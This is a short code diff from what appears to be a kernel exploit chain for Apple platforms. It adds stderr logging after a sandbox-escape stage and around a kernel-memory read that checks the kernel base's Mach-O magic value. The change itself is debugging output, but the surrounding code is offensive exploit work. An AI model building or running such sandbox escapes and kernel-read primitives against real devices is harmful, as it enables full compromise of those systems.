@@ -143,11 +143,14 @@ int main(int argc, char **argv) {
         /* Filesystem I/O is safe now: persist progress before the riskier
          * task-port / list-walk stages. */
         usleep(300 * 1000);
-        stage_flush();
+        fprintf(stderr, "[KXP] post-sbx: sandbox escaped, entering kread sanity\n");
+        fflush(stderr);
 
         /* ---- 4. kread sanity ---- */
         {
             uint64_t magic = kxp_kread64(kxp_kbase());
+            fprintf(stderr, "[KXP] post-sbx: kread64(kbase)=0x%llx\n", magic);
+            fflush(stderr);
             rc = (magic == 0x100000cfeedfacfULL) ? 0 : -1;
             stage_add("kread64(kbase)==MH_MAGIC", rc);
             stage_note("0x%llx", magic);
